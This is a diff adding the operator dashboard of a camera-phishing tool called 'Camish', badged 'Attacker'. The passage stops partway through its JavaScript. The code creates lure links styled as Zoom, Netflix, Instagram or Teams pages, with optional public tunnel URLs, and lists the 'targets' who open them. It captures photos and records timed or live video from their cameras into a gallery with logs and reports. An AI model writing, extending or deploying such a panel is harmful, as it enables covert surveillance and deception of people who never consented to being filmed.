@@ -1,0 +1,1008 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Camish — Control Panel</title>
+<link href="https://fonts.googleapis.com/css2?family=DM+Mono:wght@400;500&family=DM+Sans:wght@400;500;600&display=swap" rel="stylesheet">
+<script src="https://cdn.socket.io/4.7.2/socket.io.min.js"></script>
+<style>
+:root{
+  --bg:#080810; --surface:#0e0e1a; --raised:#141424; --card:#111120;
+  --border:rgba(255,255,255,.09); --bmd:rgba(255,255,255,.18);
+  --white:#fff; --off:#d4d4ee; --muted:#8080b0; --dim:#4a4a72;
+  --red:#e8294c; --red-d:rgba(232,41,76,.09); --red-b:rgba(232,41,76,.24);
+  --green:#1ed760; --green-d:rgba(30,215,96,.08); --green-b:rgba(30,215,96,.2);
+  --amber:#f59e0b; --amber-d:rgba(245,158,11,.09); --amber-b:rgba(245,158,11,.22);
+  --blue:#3b82f6; --blue-d:rgba(59,130,246,.09); --blue-b:rgba(59,130,246,.24);
+  --purple:#a78bfa;
+  --mono:'DM Mono',monospace; --sans:'DM Sans',sans-serif;
+}
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box;}
+body{background:var(--bg);color:var(--off);font-family:var(--sans);height:100vh;display:flex;flex-direction:column;-webkit-font-smoothing:antialiased;font-size:13px;overflow:hidden;}
+
+/* ── NAV ─────────────────────────────────────────────────────────── */
+.nav{
+  flex-shrink:0; height:50px; display:flex; align-items:center; padding:0 18px; gap:10px;
+  border-bottom:1px solid var(--border); background:rgba(8,8,16,.97);
+  z-index:200;
+}
+.logo{font-family:var(--mono);font-size:.9rem;font-weight:500;color:var(--white);letter-spacing:.04em;}
+.logo em{color:var(--red);font-style:normal;}
+.badge{font-family:var(--mono);font-size:.52rem;letter-spacing:.14em;text-transform:uppercase;padding:2px 7px;border-radius:3px;background:var(--red-d);color:var(--red);border:1px solid var(--red-b);display:flex;align-items:center;gap:3px;}
+.badge-dot{width:4px;height:4px;border-radius:50%;background:var(--red);animation:blink 1.4s ease infinite;}
+.nav-right{margin-left:auto;display:flex;align-items:center;gap:10px;}
+.conn{font-family:var(--mono);font-size:.58rem;display:flex;align-items:center;gap:5px;color:var(--muted);}
+.cdot{width:6px;height:6px;border-radius:50%;background:var(--dim);}
+.cdot.on{background:var(--green);animation:blink 2s ease infinite;}
+
+/* ── TABS ────────────────────────────────────────────────────────── */
+.tabs{flex-shrink:0;display:flex;border-bottom:1px solid var(--border);background:rgba(5,5,13,.9);}
+.tab{font-family:var(--mono);font-size:.6rem;letter-spacing:.07em;padding:9px 18px;border:none;background:none;color:var(--muted);cursor:pointer;border-bottom:2px solid transparent;transition:all .14s;display:flex;align-items:center;gap:6px;white-space:nowrap;}
+.tab:hover{color:var(--off);}
+.tab.on{color:var(--white);border-bottom-color:var(--red);}
+.ct{font-size:.52rem;background:var(--raised);border:1px solid var(--border);padding:1px 5px;border-radius:100px;color:var(--muted);}
+.tab.on .ct{background:var(--red-d);border-color:var(--red-b);color:var(--red);}
+
+/* ── BODY LAYOUT ─────────────────────────────────────────────────── */
+.body{flex:1;display:grid;grid-template-columns:1fr 280px;overflow:hidden;}
+.main{overflow-y:auto;padding:16px 18px;display:flex;flex-direction:column;gap:14px;}
+.sidebar{border-left:1px solid var(--border);display:flex;flex-direction:column;overflow:hidden;}
+
+/* ── VIEWS ───────────────────────────────────────────────────────── */
+.view{display:none;flex-direction:column;gap:12px;}
+.view.on{display:flex;}
+
+/* ── ROW HELPERS ─────────────────────────────────────────────────── */
+.row{display:flex;align-items:center;gap:8px;flex-wrap:wrap;}
+.row-between{display:flex;align-items:center;justify-content:space-between;gap:8px;flex-wrap:wrap;}
+.col{display:flex;flex-direction:column;gap:6px;}
+.label{font-family:var(--mono);font-size:.55rem;letter-spacing:.13em;text-transform:uppercase;color:var(--muted);display:flex;align-items:center;gap:6px;}
+.dot{width:5px;height:5px;border-radius:50%;}
+.dot.g{background:var(--green);animation:blink 1.8s ease infinite;}
+.dot.r{background:var(--red);animation:blink 1.3s ease infinite;}
+.dot.a{background:var(--amber);}
+
+/* ── CAMPAIGN CARDS ──────────────────────────────────────────────── */
+.c-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(260px,1fr));gap:9px;}
+.c-card{background:var(--card);border:1px solid var(--border);border-radius:8px;overflow:hidden;transition:border-color .18s;}
+.c-card:hover{border-color:var(--bmd);}
+.c-card.s-active  {border-left:3px solid var(--green);}
+.c-card.s-paused  {border-left:3px solid var(--amber);opacity:.8;}
+.c-card.s-stopped {border-left:3px solid var(--dim);opacity:.5;}
+
+.c-head{padding:10px 13px;border-bottom:1px solid var(--border);display:flex;align-items:center;gap:8px;}
+.c-name{font-size:.82rem;font-weight:600;color:var(--white);flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;}
+.c-body{padding:11px 13px;display:flex;flex-direction:column;gap:9px;}
+
+/* Link box */
+.c-link{
+  display:flex;align-items:center;gap:6px;
+  background:var(--bg);border:1px solid var(--blue-b);border-radius:5px;
+  padding:7px 10px;font-family:var(--mono);font-size:.62rem;color:var(--blue);
+  cursor:pointer;transition:background .13s;overflow:hidden;
+}
+.c-link:hover{background:var(--blue-d);}
+.c-link-txt{flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;}
+.c-link-ico{flex-shrink:0;opacity:.45;font-size:.65rem;}
+.c-link-warn{font-family:var(--mono);font-size:.55rem;color:var(--muted);}
+
+/* Stats */
+.c-stats{display:grid;grid-template-columns:repeat(3,1fr);gap:5px;}
+.c-stat{background:var(--raised);border-radius:4px;padding:7px 8px;text-align:center;}
+.c-stat-n{font-size:1.15rem;font-weight:700;color:var(--white);line-height:1;font-family:var(--mono);}
+.c-stat-l{font-size:.5rem;letter-spacing:.09em;text-transform:uppercase;color:var(--muted);margin-top:2px;}
+
+/* Actions */
+.c-actions{display:flex;gap:5px;flex-wrap:wrap;padding-top:3px;border-top:1px solid var(--border);}
+
+/* Template badge */
+.tbadge{display:inline-flex;align-items:center;gap:3px;font-family:var(--mono);font-size:.54rem;padding:2px 6px;border-radius:3px;}
+.tbadge.zoom{background:rgba(45,140,255,.09);color:#4da3ff;border:1px solid rgba(45,140,255,.2);}
+.tbadge.netflix{background:rgba(229,9,20,.09);color:#ff4d55;border:1px solid rgba(229,9,20,.2);}
+.tbadge.instagram{background:rgba(188,24,136,.09);color:#e040a0;border:1px solid rgba(188,24,136,.2);}
+.tbadge.teams{background:rgba(98,100,167,.1);color:#8e90d0;border:1px solid rgba(98,100,167,.22);}
+
+/* Status pill */
+.spill{font-family:var(--mono);font-size:.5rem;letter-spacing:.09em;text-transform:uppercase;padding:2px 6px;border-radius:100px;display:inline-flex;align-items:center;gap:3px;}
+.spill.active{background:var(--green-d);color:var(--green);border:1px solid var(--green-b);}
+.spill.paused{background:var(--amber-d);color:var(--amber);border:1px solid var(--amber-b);}
+.spill.stopped,.spill.waiting{background:var(--dim);color:var(--muted);}
+.spill.captured{background:var(--red-d);color:var(--red);border:1px solid var(--red-b);}
+.spill.recording{background:var(--red-d);color:var(--red);border:1px solid var(--red-b);}
+.spd{width:3px;height:3px;border-radius:50%;background:currentColor;animation:blink 1.2s ease infinite;}
+
+/* ── TARGETS VIEW ────────────────────────────────────────────────── */
+/* Recording toolbar — always visible at top of targets view */
+.rec-toolbar{
+  background:var(--card);border:1px solid var(--border);border-radius:8px;
+  padding:11px 14px;display:flex;align-items:center;gap:10px;flex-wrap:wrap;
+}
+.rt-divider{width:1px;height:20px;background:var(--border);flex-shrink:0;}
+
+/* Mode toggle */
+.mode-toggle{display:flex;background:var(--bg);border:1px solid var(--border);border-radius:5px;overflow:hidden;}
+.mt-btn{font-family:var(--mono);font-size:.58rem;padding:5px 10px;border:none;background:none;color:var(--muted);cursor:pointer;transition:all .13s;}
+.mt-btn.on{background:var(--raised);color:var(--white);}
+
+/* Duration inputs */
+.dur-inp{width:44px;background:var(--bg);border:1px solid var(--border);color:var(--off);font-family:var(--mono);font-size:.62rem;padding:5px 6px;border-radius:4px;text-align:center;outline:none;}
+.dur-inp:focus{border-color:var(--bmd);}
+.dur-sel{background:var(--bg);border:1px solid var(--border);color:var(--muted);font-family:var(--mono);font-size:.6rem;padding:5px 6px;border-radius:4px;cursor:pointer;outline:none;}
+
+.live-timer{font-family:var(--mono);font-size:.65rem;color:var(--red);min-width:38px;font-weight:500;}
+
+/* Campaign groups */
+.tg{background:var(--card);border:1px solid var(--border);border-radius:8px;overflow:hidden;margin-bottom:10px;}
+.tg:last-child{margin-bottom:0;}
+.tg-head{
+  padding:9px 13px;border-bottom:1px solid var(--border);
+  display:flex;align-items:center;justify-content:space-between;gap:8px;
+  background:var(--raised);
+}
+.tg-title{font-size:.8rem;font-weight:600;color:var(--white);display:flex;align-items:center;gap:7px;}
+.tg-sub{font-family:var(--mono);font-size:.56rem;color:var(--muted);}
+.tg-controls{display:flex;align-items:center;gap:5px;flex-wrap:wrap;}
+.tg-timer{font-family:var(--mono);font-size:.6rem;color:var(--red);}
+
+.tg-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(160px,1fr));gap:7px;padding:9px;}
+
+/* Target cards */
+.t-card{background:var(--surface);border:1px solid var(--border);border-radius:6px;overflow:hidden;transition:border-color .13s;}
+.t-card.s-active   {border-color:rgba(30,215,96,.25);}
+.t-card.s-captured {border-color:var(--red-b);}
+.t-card.s-recording{border-color:var(--red);box-shadow:0 0 0 1px var(--red-b);}
+.t-card.s-waiting  {border-color:var(--border);}
+
+.t-head{padding:7px 9px;border-bottom:1px solid var(--border);display:flex;align-items:center;justify-content:space-between;gap:4px;}
+.t-alias{font-size:.73rem;font-weight:600;color:var(--white);overflow:hidden;text-overflow:ellipsis;white-space:nowrap;}
+.t-body{padding:8px 9px;display:flex;flex-direction:column;gap:6px;}
+
+.t-snap{width:100%;aspect-ratio:16/9;background:#000;border-radius:4px;overflow:hidden;display:flex;align-items:center;justify-content:center;font-size:1.1rem;position:relative;}
+.t-snap img{width:100%;height:100%;object-fit:cover;}
+.t-snap-tag{position:absolute;top:3px;right:3px;font-family:var(--mono);font-size:.46rem;font-weight:700;letter-spacing:.06em;padding:1px 4px;border-radius:2px;}
+.t-snap-tag.new{background:var(--red);color:#fff;}
+.t-snap-tag.rec{background:var(--red);color:#fff;display:flex;align-items:center;gap:2px;}
+.t-snap-tag.rec::before{content:'';width:4px;height:4px;border-radius:50%;background:#fff;animation:blink .8s ease infinite;}
+
+.t-meta{font-family:var(--mono);font-size:.55rem;color:var(--muted);line-height:1.8;}
+.t-meta strong{color:var(--off);}
+
+/* Per-target controls — clearly separated section */
+.t-ctrl{border-top:1px solid var(--border);padding-top:6px;display:flex;flex-direction:column;gap:4px;}
+.t-ctrl-label{font-family:var(--mono);font-size:.5rem;letter-spacing:.1em;text-transform:uppercase;color:var(--muted);}
+.t-ctrl-row{display:grid;grid-template-columns:1fr 1fr;gap:4px;}
+
+/* ── CAPTURES VIEW ───────────────────────────────────────────────── */
+.gallery{display:grid;grid-template-columns:repeat(auto-fill,minmax(110px,1fr));gap:7px;}
+.g-item{background:var(--card);border:1px solid var(--border);border-radius:6px;overflow:hidden;animation:fadeUp .22s ease both;}
+.g-item img{width:100%;aspect-ratio:4/3;object-fit:cover;display:block;}
+.g-foot{padding:5px 7px;}
+.g-meta{font-family:var(--mono);font-size:.52rem;color:var(--muted);display:flex;flex-direction:column;gap:1px;}
+.g-meta strong{color:var(--off);}
+.g-item.vid{grid-column:span 2;}
+.g-item video{width:100%;display:block;}
+
+/* ── SIDEBAR ─────────────────────────────────────────────────────── */
+.sb-stats{padding:12px 14px;border-bottom:1px solid var(--border);flex-shrink:0;}
+.sb-grid{display:grid;grid-template-columns:1fr 1fr;gap:5px;}
+.sb-stat{background:var(--raised);border-radius:4px;padding:8px 9px;}
+.sb-n{font-size:1.3rem;font-weight:700;color:var(--white);line-height:1;font-family:var(--mono);}
+.sb-l{font-size:.48rem;letter-spacing:.1em;text-transform:uppercase;color:var(--muted);margin-top:2px;}
+
+.log-wrap{flex:1;display:flex;flex-direction:column;overflow:hidden;}
+.log-head{padding:8px 12px;border-bottom:1px solid var(--border);display:flex;align-items:center;justify-content:space-between;font-family:var(--mono);font-size:.54rem;letter-spacing:.1em;text-transform:uppercase;color:var(--muted);flex-shrink:0;}
+.log-body{flex:1;overflow-y:auto;padding:7px 10px;font-family:var(--mono);font-size:.57rem;line-height:1.95;background:rgba(0,0,0,.4);}
+.log-body::-webkit-scrollbar{width:2px;}
+.log-body::-webkit-scrollbar-thumb{background:var(--dim);}
+.log-line{display:flex;gap:6px;}
+.lt{color:var(--dim);flex-shrink:0;min-width:44px;}
+.lk{flex-shrink:0;min-width:60px;font-size:.52rem;letter-spacing:.08em;text-transform:uppercase;}
+.lk.connect{color:var(--green);}.lk.disconnect{color:var(--muted);}.lk.camera{color:var(--amber);}
+.lk.photo,.lk.video{color:var(--red);}.lk.command{color:var(--blue);}.lk.campaign{color:var(--purple);}
+.lk.cleanup,.lk.attacker,.lk.system,.lk.error{color:var(--dim);}
+.ld{color:var(--off);flex:1;word-break:break-word;}
+.lc{color:var(--dim);font-size:.5rem;}
+
+.sb-footer{padding:9px 12px;border-top:1px solid var(--border);display:flex;gap:5px;flex-shrink:0;}
+
+/* ── MODAL ───────────────────────────────────────────────────────── */
+.overlay{position:fixed;inset:0;background:rgba(0,0,0,.78);backdrop-filter:blur(12px);z-index:500;display:flex;align-items:center;justify-content:center;padding:16px;}
+.overlay.hidden{display:none;}
+.modal{background:var(--surface);border:1px solid var(--bmd);border-radius:10px;width:100%;max-width:480px;overflow:hidden;animation:popIn .25s cubic-bezier(.34,1.56,.64,1) both;}
+.modal-bar{height:2px;background:linear-gradient(90deg,var(--red),transparent);}
+.modal-head{padding:16px 18px 12px;display:flex;align-items:center;justify-content:space-between;}
+.modal-title{font-size:.9rem;font-weight:600;color:var(--white);}
+.modal-x{background:none;border:none;color:var(--muted);cursor:pointer;font-size:1rem;transition:color .13s;}
+.modal-x:hover{color:var(--white);}
+.modal-body{padding:0 18px 18px;display:flex;flex-direction:column;gap:10px;}
+
+.field{display:flex;flex-direction:column;gap:5px;}
+.fl{font-family:var(--mono);font-size:.55rem;letter-spacing:.12em;text-transform:uppercase;color:var(--muted);}
+.fi,.fs,.ft{background:rgba(0,0,0,.4);border:1px solid var(--border);border-radius:5px;padding:8px 10px;font-family:var(--mono);font-size:.75rem;color:var(--white);outline:none;transition:border-color .13s;width:100%;}
+.fi:focus,.fs:focus,.ft:focus{border-color:var(--bmd);}
+.fi::placeholder{color:var(--dim);}
+.fs option{background:var(--surface);}
+.ft{resize:vertical;min-height:50px;line-height:1.5;}
+.fgrid{display:grid;grid-template-columns:1fr 1fr;gap:9px;}
+.fhint{font-family:var(--mono);font-size:.57rem;margin-top:2px;}
+.fhint.ok{color:var(--green);}.fhint.err{color:var(--red);}.fhint.dim{color:var(--muted);}
+
+.puburl-box{background:var(--raised);border:1px solid var(--border);border-radius:6px;padding:10px 12px;}
+.puburl-box p{font-family:var(--mono);font-size:.6rem;color:var(--muted);line-height:1.7;margin-bottom:7px;}
+.puburl-box strong{color:var(--amber);}
+
+.modal-foot{display:flex;gap:6px;justify-content:flex-end;margin-top:4px;}
+
+/* ── BUTTONS ─────────────────────────────────────────────────────── */
+.btn{display:inline-flex;align-items:center;justify-content:center;gap:4px;font-family:var(--mono);font-size:.6rem;font-weight:500;letter-spacing:.04em;padding:6px 11px;border-radius:4px;border:1px solid var(--border);background:var(--raised);color:var(--off);cursor:pointer;transition:all .12s;white-space:nowrap;}
+.btn:hover{background:var(--dim);border-color:var(--bmd);color:var(--white);}
+.btn.primary{background:var(--white);color:var(--bg);border-color:var(--white);font-weight:700;}
+.btn.primary:hover{background:#e8e8f0;}
+.btn.danger{background:var(--red-d);color:var(--red);border-color:var(--red-b);}
+.btn.danger:hover{background:rgba(232,41,76,.18);}
+.btn.success{background:var(--green-d);color:var(--green);border-color:var(--green-b);}
+.btn.amber{background:var(--amber-d);color:var(--amber);border-color:var(--amber-b);}
+.btn.sm{padding:4px 8px;font-size:.57rem;border-radius:3px;}
+.btn.xs{padding:3px 6px;font-size:.54rem;border-radius:3px;}
+.btn.full{width:100%;}
+.btn:disabled{opacity:.2;cursor:not-allowed;pointer-events:none;}
+
+/* ── EMPTY ───────────────────────────────────────────────────────── */
+.empty{text-align:center;padding:28px 14px;font-family:var(--mono);font-size:.6rem;color:var(--dim);border:1px dashed var(--border);border-radius:8px;}
+.ei{font-size:1.5rem;display:block;margin-bottom:6px;}
+
+/* ── TOAST ───────────────────────────────────────────────────────── */
+.toasts{position:fixed;bottom:16px;right:16px;z-index:9000;display:flex;flex-direction:column;gap:5px;align-items:flex-end;pointer-events:none;}
+.toast{background:var(--surface);border:1px solid var(--bmd);border-radius:5px;padding:8px 13px;font-family:var(--mono);font-size:.62rem;color:var(--off);max-width:250px;animation:slideIn .2s ease both;box-shadow:0 4px 18px rgba(0,0,0,.5);}
+.toast.danger{border-color:var(--red-b);}.toast.ok{border-color:var(--green-b);}
+
+.ctip{position:fixed;background:var(--green);color:#000;font-family:var(--mono);font-size:.58rem;padding:3px 8px;border-radius:3px;pointer-events:none;z-index:9999;animation:fadeUp .1s ease both;}
+
+@keyframes blink{0%,100%{opacity:1}50%{opacity:.2}}
+@keyframes fadeUp{from{opacity:0;transform:translateY(5px)}to{opacity:1;transform:translateY(0)}}
+@keyframes popIn{from{opacity:0;transform:scale(.9)}to{opacity:1;transform:scale(1)}}
+@keyframes slideIn{from{opacity:0;transform:translateX(8px)}to{opacity:1;transform:translateX(0)}}
+
+@media(max-width:800px){
+  .body{grid-template-columns:1fr;height:auto;overflow:auto;}
+  .sidebar{border-left:none;border-top:1px solid var(--border);max-height:220px;}
+}
+</style>
+</head>
+<body>
+
+<!-- NAV -->
+<nav class="nav">
+  <div class="logo">Cam<em>ish</em></div>
+  <div class="badge"><div class="badge-dot"></div>Attacker</div>
+  <div class="nav-right">
+    <div class="conn"><div class="cdot" id="cdot"></div><span id="clabel">Connecting</span></div>
+  </div>
+</nav>
+
+<!-- TABS -->
+<div class="tabs">
+  <button class="tab on" id="tab-c" onclick="go('c')">🎯 Campaigns <span class="ct" id="ct-c">0</span></button>
+  <button class="tab"    id="tab-t" onclick="go('t')">📱 Targets   <span class="ct" id="ct-t">0</span></button>
+  <button class="tab"    id="tab-x" onclick="go('x')">📷 Captures  <span class="ct" id="ct-x">0</span></button>
+</div>
+
+<!-- BODY -->
+<div class="body">
+<div class="main">
+
+  <!-- ═══════════════════════════════════════════════════════
+       CAMPAIGNS TAB — create, manage, share links
+  ═══════════════════════════════════════════════════════ -->
+  <div class="view on" id="view-c">
+
+    <div class="row-between">
+      <div class="label"><div class="dot a"></div>Campaigns <span class="ct" id="camp-ct">0</span></div>
+      <div class="row">
+        <button class="btn sm" onclick="dlReport()">⬇ Report</button>
+        <button class="btn sm danger" onclick="clearAll()">🗑 Clear</button>
+        <button class="btn primary sm" onclick="openCreate()">＋ New Campaign</button>
+      </div>
+    </div>
+
+    <div class="c-grid" id="c-grid">
+      <div class="empty" id="c-empty" style="grid-column:1/-1">
+        <span class="ei">🎯</span>
+        No campaigns yet.<br>
+        Create one to get a shareable link.
+      </div>
+    </div>
+
+
+
+  </div>
+
+  <!-- ═══════════════════════════════════════════════════════
+       TARGETS TAB — all controls live here
+  ═══════════════════════════════════════════════════════ -->
+  <div class="view" id="view-t">
+
+    <!-- Recording toolbar — global controls across all targets -->
+    <div class="rec-toolbar">
+      <div class="label" style="flex-shrink:0;"><div class="dot r"></div>Recording</div>
+      <div class="rt-divider"></div>
+
+      <!-- Mode -->
+      <div class="mode-toggle">
+        <button class="mt-btn on" id="mt-timed" onclick="setMode('timed')">⏱ Timed</button>
+        <button class="mt-btn"    id="mt-live"  onclick="setMode('live')">🔴 Live</button>
+      </div>
+
+      <!-- Duration (timed only) -->
+      <div id="dur-row" class="row">
+        <input  class="dur-inp" id="dur-val" type="number" min="1" max="3600" value="10">
+        <select class="dur-sel" id="dur-unit">
+          <option value="1">sec</option>
+          <option value="60">min</option>
+        </select>
+      </div>
+
+      <div class="rt-divider"></div>
+
+      <!-- Global actions -->
+      <button class="btn sm danger"  onclick="allCapture()">📸 Capture All</button>
+      <button class="btn sm amber"   id="all-rec"  onclick="allRecord()">⏺ Record All</button>
+      <button class="btn sm danger"  id="all-stop" onclick="allStop()" style="display:none;">⏹ Stop All</button>
+      <span class="live-timer" id="all-timer"></span>
+    </div>
+
+    <!-- Per-campaign target groups -->
+    <div id="tg-wrap">
+      <div class="empty" id="t-empty"><span class="ei">📱</span>No targets connected.<br>Share a campaign link to get started.</div>
+    </div>
+
+  </div>
+
+  <!-- ═══════════════════════════════════════════════════════
+       CAPTURES TAB
+  ═══════════════════════════════════════════════════════ -->
+  <div class="view" id="view-x">
+    <div class="row-between">
+      <div class="label"><div class="dot r"></div>Photos <span class="ct" id="pc">0</span></div>
+    </div>
+    <div class="gallery" id="photo-g">
+      <div class="empty" style="grid-column:1/-1"><span class="ei">📷</span>Photos appear here live</div>
+    </div>
+    <div id="vid-section" style="display:none;">
+      <div class="label" style="margin-top:8px;margin-bottom:6px;"><div class="dot r"></div>Videos <span class="ct" id="vc">0</span></div>
+      <div class="gallery" id="video-g"></div>
+    </div>
+  </div>
+
+</div><!-- /main -->
+
+<!-- SIDEBAR -->
+<aside class="sidebar">
+  <div class="sb-stats">
+    <div class="label" style="margin-bottom:9px;"><div class="dot g"></div>Session</div>
+    <div class="sb-grid">
+      <div class="sb-stat"><div class="sb-n" id="sn-c">0</div><div class="sb-l">Campaigns</div></div>
+      <div class="sb-stat"><div class="sb-n" id="sn-t">0</div><div class="sb-l">Targets</div></div>
+      <div class="sb-stat"><div class="sb-n" id="sn-a">0</div><div class="sb-l">Active</div></div>
+      <div class="sb-stat"><div class="sb-n" id="sn-p">0</div><div class="sb-l">Photos</div></div>
+    </div>
+  </div>
+  <div class="log-wrap">
+    <div class="log-head">Events <button class="btn xs" onclick="clearLog()">Clear</button></div>
+    <div class="log-body" id="log-body"></div>
+  </div>
+  <div class="sb-footer">
+    <button class="btn sm full" onclick="dlReport()">⬇ Report</button>
+  </div>
+</aside>
+</div><!-- /body -->
+
+<!-- NEW CAMPAIGN MODAL -->
+<div class="overlay hidden" id="modal" onclick="if(event.target===this)closeCreate()">
+  <div class="modal" onclick="event.stopPropagation()">
+    <div class="modal-bar"></div>
+    <div class="modal-head">
+      <div class="modal-title">New Campaign</div>
+      <button class="modal-x" onclick="closeCreate()">✕</button>
+    </div>
+    <div class="modal-body">
+
+      <div class="field">
+        <div class="fl">Campaign Name</div>
+        <input class="fi" id="f-name" placeholder="e.g. Zoom Lab Session 1" autocomplete="off">
+      </div>
+
+      <div class="fgrid">
+        <div class="field">
+          <div class="fl">URL Path <span style="color:var(--dim);font-size:.5rem;">— custom slug</span></div>
+          <input class="fi" id="f-slug" placeholder="e.g. verify-now" oninput="slugHint()" autocomplete="off">
+          <div class="fhint dim" id="f-slug-hint">Letters, numbers, dashes — 3 to 60 chars</div>
+        </div>
+        <div class="field">
+          <div class="fl">Template</div>
+          <select class="fs" id="f-tmpl">
+            <option value="zoom">📹 Zoom</option>
+            <option value="netflix">🎬 Netflix</option>
+            <option value="instagram">📸 Instagram</option>
+            <option value="teams">💼 Teams</option>
+          </select>
+        </div>
+      </div>
+
+      <div class="puburl-box">
+        <p><strong>🌐 Sharing over internet?</strong> Paste your public URL here so the shareable link and social previews show the real address — not your local IP. Works with any tunnel or hosted server.</p>
+        <div class="field" style="margin-top:0;">
+          <input class="fi" id="f-puburl" placeholder="https://your-public-url.com  (leave blank for LAN only)" oninput="slugHint()">
+        </div>
+      </div>
+
+      <div class="field">
+        <div class="fl">Internal Note <span style="color:var(--dim);font-size:.5rem;">(optional)</span></div>
+        <textarea class="ft" id="f-note" placeholder="Not shown to target"></textarea>
+      </div>
+
+      <div class="modal-foot">
+        <button class="btn sm" onclick="closeCreate()">Cancel</button>
+        <button class="btn primary sm" onclick="createCampaign()">Create →</button>
+      </div>
+
+    </div>
+  </div>
+</div>
+
+<div class="toasts" id="toasts"></div>
+
+<!-- LIGHTBOX -->
+<div id="lb" style="display:none;position:fixed;inset:0;z-index:9990;background:rgba(0,0,0,.92);
+     backdrop-filter:blur(8px);align-items:center;justify-content:center;flex-direction:column;gap:12px;"
+     onclick="lbClose()">
+  <img id="lb-img" src="" style="max-width:92vw;max-height:82vh;border-radius:6px;object-fit:contain;box-shadow:0 8px 48px rgba(0,0,0,.7);" onclick="event.stopPropagation()">
+  <div style="display:flex;gap:10px;" onclick="event.stopPropagation()">
+    <a id="lb-dl" href="" download class="btn sm success" style="text-decoration:none;">⬇ Download</a>
+    <button class="btn sm" onclick="lbClose()">✕ Close</button>
+  </div>
+</div>
+
+<script>
+let TOKEN     = '{{ token }}';
+let campaigns = {};  // slug → obj
+let targets   = {};  // sid  → obj
+let logBuf    = [];
+let photoCt   = 0, videoCt = 0;
+let recMode   = 'timed';
+let liveOn    = false;
+let liveInt   = null;
+let liveSec   = 0;
+let recSids   = new Set();  // sids currently recording
+
+// ── Socket ──────────────────────────────────────────────────────────────────
+const socket = io();
+socket.on('connect',    () => { socket.emit('attacker_connect'); setConn(true);  });
+socket.on('disconnect', () => setConn(false));
+
+socket.on('init_state', d => {
+  TOKEN = d.token;
+  d.campaigns.forEach(c => { campaigns[c.slug]=c; drawCampaign(c.slug); });
+  d.targets.forEach(t   => { targets[t.sid]=t;    drawTarget(t.sid);    });
+  d.events.forEach(e    => addLog(e));
+  stats();
+});
+
+socket.on('campaign_created', c => { campaigns[c.slug]=c; drawCampaign(c.slug); stats(); });
+socket.on('campaign_updated', c => { campaigns[c.slug]=c; drawCampaign(c.slug); });
+socket.on('campaign_deleted', d => {
+  delete campaigns[d.slug];
+  document.getElementById('cc-'+d.slug)?.remove();
+  emptyCampaigns(); stats();
+});
+socket.on('campaign_hit', d => {
+  if(campaigns[d.slug]){ campaigns[d.slug].hits=d.hits; drawCampaign(d.slug); }
+});
+
+socket.on('target_joined', t => {
+  targets[t.sid]=t; drawTarget(t.sid); stats();
+  toast('📱 '+t.alias+' → '+t.campaign,'ok');
+  go('t');
+});
+socket.on('target_left', d => {
+  const a=targets[d.sid]?.alias;
+  delete targets[d.sid]; recSids.delete(d.sid);
+  document.getElementById('tc-'+d.sid)?.remove();
+  cleanGroups(); stats();
+  if(a) toast('💨 '+a+' left','');
+});
+socket.on('target_status_update', d => {
+  if(targets[d.sid]){ Object.assign(targets[d.sid],d); drawTarget(d.sid); stats(); }
+});
+
+socket.on('photo_received', d => {
+  photoCt++;
+  ['pc','sn-p','ct-x'].forEach(id => { const el=document.getElementById(id); if(el) el.textContent=id==='ct-x'?photoCt+videoCt:photoCt; });
+  if(targets[d.sid]){ targets[d.sid].lastSnap=d.image; drawTarget(d.sid); }
+  if(campaigns[d.slug]) campaigns[d.slug].captures++;
+  drawCampaign(d.slug);
+  addPhoto(d);
+  toast('📸 '+d.alias,'danger');
+  flashTab('ct-x');
+});
+
+socket.on('video_received', d => {
+  videoCt++;
+  document.getElementById('vc').textContent  = videoCt;
+  document.getElementById('ct-x').textContent = photoCt+videoCt;
+  document.getElementById('vid-section').style.display = '';
+  recSids.delete(d.sid);
+  if(targets[d.sid]){ targets[d.sid].status='active'; drawTarget(d.sid); }
+  addVideo(d);
+  toast('🎥 '+d.alias+' video ready','danger');
+});
+
+socket.on('log_update', addLog);
+
+// ── Tab navigation ───────────────────────────────────────────────────────────
+function go(tab) {
+  ['c','t','x'].forEach(t => {
+    document.getElementById('view-'+t).classList.toggle('on', t===tab);
+    document.getElementById('tab-'+t).classList.toggle('on',  t===tab);
+  });
+}
+
+// ── Campaign rendering ───────────────────────────────────────────────────────
+function drawCampaign(slug) {
+  const c = campaigns[slug];
+  if(!c) return;
+  document.getElementById('c-empty')?.remove();
+
+  let el = document.getElementById('cc-'+slug);
+  if(!el){ el=document.createElement('div'); el.id='cc-'+slug; document.getElementById('c-grid').appendChild(el); }
+
+  const base    = (c.puburl||'').trim().replace(/\/$/,'') || (location.protocol+'//'+location.host);
+  const fullUrl = base+'/'+slug;
+  const icons   = {zoom:'📹',netflix:'🎬',instagram:'📸',teams:'💼'};
+  const actT    = Object.values(targets).filter(t=>t.slug===slug).length;
+
+  el.className = 'c-card s-'+c.status;
+  el.innerHTML = `
+    <div class="c-head">
+      <span class="tbadge ${c.template}">${icons[c.template]||'🌐'} ${c.template}</span>
+      <span class="c-name" title="${esc(c.name)}">${esc(c.name)}</span>
+      <span class="spill ${c.status}"><span class="spd"></span>${c.status}</span>
+    </div>
+    <div class="c-body">
+      <div>
+        <div style="font-family:var(--mono);font-size:.52rem;letter-spacing:.1em;text-transform:uppercase;color:var(--muted);margin-bottom:4px;">Shareable Link</div>
+        <div class="c-link" onclick="event.stopPropagation();cp('${esc(fullUrl)}',this)" title="${esc(fullUrl)} — click to copy">
+          <span>🔗</span>
+          <span class="c-link-txt" style="direction:rtl;unicode-bidi:plaintext;">${esc(fullUrl)}</span>
+          <span class="c-link-ico">📋</span>
+        </div>
+        ${!c.puburl ? '<div class="c-link-warn">⚠ LAN only — add a public URL when creating for internet sharing</div>' : ''}
+      </div>
+      <div class="c-stats">
+        <div class="c-stat"><div class="c-stat-n">${c.hits}</div><div class="c-stat-l">Opened</div></div>
+        <div class="c-stat"><div class="c-stat-n">${c.captures}</div><div class="c-stat-l">Captures</div></div>
+        <div class="c-stat"><div class="c-stat-n">${actT}</div><div class="c-stat-l">Live</div></div>
+      </div>
